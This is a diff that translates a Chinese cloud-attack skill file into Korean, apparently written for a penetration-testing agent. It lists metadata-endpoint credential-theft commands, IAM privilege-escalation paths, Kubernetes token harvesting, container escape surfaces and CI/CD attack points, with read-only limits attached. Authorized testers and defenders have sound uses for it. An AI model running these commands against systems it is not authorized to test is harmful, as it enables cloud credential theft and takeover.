@@ -1,58 +1,58 @@
 ---
 name: cloud-attack-methods
-description: 目标使用云服务/容器/K8s，或拿到云凭据(AK/SK/Token)、发现 SSRF 与元数据服务时调用——云元数据利用、STS/IAM 提权、对象存储、K8s 逃逸、CI/CD 凭据链。
+description: "대상이 클라우드 서비스/컨테이너/K8s를 사용하거나, 클라우드 자격 증명(AK/SK/Token)을 확보했거나, SSRF와 메타데이터 서비스를 발견했을 때 호출 — 클라우드 메타데이터 악용, STS/IAM 권한 상승, 객체 스토리지, K8s 탈출, CI/CD 자격 증명 체인."
 tags:
   cwe: [CWE-918, CWE-522, CWE-269, CWE-284]
   attack: [T1552.005, T1078.004, T1611, T1195]
   class: [cloud, kubernetes, container, cicd, metadata]
 ---
 
-# 云与容器攻击手法
+# 클라우드 및 컨테이너 공격 기법
 
-## 云元数据（SSRF/命令执行后的第一站）
+## 클라우드 메타데이터(SSRF/명령 실행 후 첫 번째 지점)
 
-- AWS：`http://169.254.169.254/latest/meta-data/iam/security-credentials/`（IMDSv1）；
-  IMDSv2 需 PUT 拿 token：`TOKEN=$(curl -X PUT -H 'X-aws-ec2-metadata-token-ttl-seconds:21600' http://169.254.169.254/latest/api/token)`；
-- 阿里云：`http://100.100.100.200/latest/meta-data/`（含 ram/security-credentials）；
-- 腾讯云：`http://metadata.tencentyun.com/latest/meta-data/`；
-- GCP：`http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token`（需 `Metadata-Flavor: Google`）；
-- Azure：`http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/`（需 Metadata: true）；
-- 拿到临时凭据立即核实权限（`aws sts get-caller-identity`），**只读验证**，不写不删。
+- AWS: `http://169.254.169.254/latest/meta-data/iam/security-credentials/`(IMDSv1);
+  IMDSv2는 PUT으로 token을 가져와야 함: `TOKEN=$(curl -X PUT -H 'X-aws-ec2-metadata-token-ttl-seconds:21600' http://169.254.169.254/latest/api/token)`;
+- 알리바바 클라우드: `http://100.100.100.200/latest/meta-data/`(ram/security-credentials 포함);
+- 텐센트 클라우드: `http://metadata.tencentyun.com/latest/meta-data/`;
+- GCP: `http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token`(`Metadata-Flavor: Google` 필요);
+- Azure: `http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/`(Metadata: true 필요);
+- 임시 자격 증명을 획득하면 즉시 권한을 확인(`aws sts get-caller-identity`), **읽기 전용 검증**, 쓰기/삭제 금지.
 
-## 云凭据滥用（授权范围内）
+## 클라우드 자격 증명 남용(권한 범위 내)
 
-- AWS：`aws configure` 后 `aws sts get-caller-identity` → `aws iam list-users/list-attached-user-policies`；
-  S3：`aws s3 ls`、`aws s3 cp s3://bucket/file -`（只读样本）；
-- 阿里云：`aliyun sts GetCallerIdentity`、`aliyun oss ls`（用 ossutil）；
-- 对象存储直连：bucket 域名 + 目录列举特征（`?prefix=&max-keys=10`）；未授权列举/下载属 L3；
-- 元数据泄露的 AK/SK 要**全文写入 fact**（含所属账号/服务），并注明来源文件/接口。
+- AWS: `aws configure` 후 `aws sts get-caller-identity` → `aws iam list-users/list-attached-user-policies`;
+  S3: `aws s3 ls`, `aws s3 cp s3://bucket/file -`(읽기 전용 샘플);
+- 알리바바 클라우드: `aliyun sts GetCallerIdentity`, `aliyun oss ls`(ossutil 사용);
+- 오브젝트 스토리지 직접 연결: bucket 도메인 + 디렉터리 목록화 특징(`?prefix=&max-keys=10`); 비인가 목록화/다운로드는 L3에 해당;
+- 메타데이터에서 유출된 AK/SK는 **전문을 fact에 기록**(소속 계정/서비스 포함)하고, 출처 파일/인터페이스를 명시.
 
-## IAM / STS 提权常见路径
+## IAM / STS 권한 상승의 흔한 경로
 
-- `iam:PassRole` + `ec2:RunInstances`（需谨慎，可能创造成本）；
-- `iam:CreatePolicyVersion` / `AttachUserPolicy` 自提权；
-- 角色信任策略过宽（`Principal: *`）；
-- OIDC 联邦信任误配（GitHub Actions → AWS，注意 subject 条件）。
-> 云上写操作一律禁止；最多 `simulate-principal-policy` 验证权限面。
+- `iam:PassRole` + `ec2:RunInstances`(주의 필요, 비용이 발생할 수 있음);
+- `iam:CreatePolicyVersion` / `AttachUserPolicy` 자체 권한 상승;
+- 역할 신뢰 정책이 지나치게 넓음(`Principal: *`);
+- OIDC 페더레이션 신뢰 오구성(GitHub Actions → AWS, subject 조건에 주의).
+> 클라우드 상의 쓰기 작업은 일절 금지; 최대 `simulate-principal-policy`로 권한 범위를 검증.
 
-## Kubernetes / 容器
+## Kubernetes / 컨테이너
 
-- 在 Pod 内先看：`/var/run/secrets/kubernetes.io/serviceaccount/token`、`env | grep -i kube`；
-- 用 token 探权限：`kubectl --token=<t> --server=https://kubernetes.default.svc auth can-i --list`；
-- 逃逸面：privileged 容器、`hostPath` 挂载、`hostPID/hostNetwork`、docker.sock 挂载
-  （`/var/run/docker.sock` 可列出宿主容器）；
-- 容器内常见凭据：环境变量、ConfigMap 挂载、镜像层历史（`docker history`）；
-- 结论要带证据：能读到宿主文件/宿主进程列表/其他命名空间资源截图。
+- Pod 내부에서 먼저 확인: `/var/run/secrets/kubernetes.io/serviceaccount/token`, `env | grep -i kube`;
+- token으로 권한 탐색: `kubectl --token=<t> --server=https://kubernetes.default.svc auth can-i --list`;
+- 탈출 가능 지점: privileged 컨테이너, `hostPath` 마운트, `hostPID/hostNetwork`, docker.sock 마운트
+  (`/var/run/docker.sock`로 호스트 컨테이너 목록 가능);
+- 컨테이너 내 흔한 자격 증명: 환경 변수, ConfigMap 마운트, 이미지 레이어 히스토리 (`docker history`);
+- 결론에는 증거를 포함: 호스트 파일/호스트 프로세스 목록/다른 네임스페이스 리소스 스크린샷을 읽을 수 있음.
 
-## CI/CD 与供应链
+## CI/CD와 공급망
 
-- Jenkins：`/script` 未授权、`/computer/(master)/script`、凭据绑定（credentials 页面）；
-- GitLab：CI 变量泄露、`/api/v4/projects` 未授权、runner token；
-- GitHub Actions：`pull_request_target` 注入、workflow 里的 secrets 引用；
-- 依赖投毒：内部 npm/pypi 源、`.npmrc`/`pip.conf` 指向的内网源。
+- Jenkins: `/script` 미인가, `/computer/(master)/script`, 자격 증명 바인딩(credentials 페이지);
+- GitLab: CI 변수 유출, `/api/v4/projects` 미인가, runner token;
+- GitHub Actions: `pull_request_target` 주입, workflow 내 secrets 참조;
+- 의존성 중독: 내부 npm/pypi 소스, `.npmrc`/`pip.conf`가 가리키는 내부망 소스.
 
-## 边界
+## 경계
 
-- 云控制面不做任何写操作（不创建资源、不改策略、不删数据）；
-- 对象存储只取最小样本证明可读；
-- 生产集群的逃逸验证到「可读宿主文件」即止，不横向到其他租户。
+- 클라우드 컨트롤 플레인에서는 어떤 쓰기 작업도 하지 않음(리소스 생성, 정책 변경, 데이터 삭제 없음);
+- 오브젝트 스토리지는 최소 샘플만 가져와 읽을 수 있음을 증명;
+- 프로덕션 클러스터의 탈출 검증은 「호스트 파일 읽기 가능」까지만 하고, 다른 테넌트로 횡적 이동하지 않음.
